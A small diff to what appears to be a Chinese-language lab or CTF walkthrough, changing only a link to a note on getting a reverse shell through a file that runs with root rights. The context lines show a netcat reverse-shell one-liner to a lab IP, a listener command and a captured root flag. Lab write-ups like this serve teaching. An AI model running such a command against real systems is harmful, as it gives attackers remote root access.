@@ -112,7 +112,7 @@ echo "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 192.168.203.129 6666
 
 nc -lvvp 6666
 ```
-原理见见[kali linux基操 4.1.6 利用有权限的文件反弹shell]({{< relref "/docs/cybersecurity/kali_linux基操/index.md#416-利用有权限的文件反弹shell" >}})
+原理见[kali linux基操 4.1.6 利用有权限的文件反弹shell](/docs/cybersecurity/kali_linux基操/index.md#416-利用有权限的文件反弹shell)
 等一会获得root权限，获得root:`3a1c85bebf8833b0ecae900fb8598b17`
 
 # 三、总结
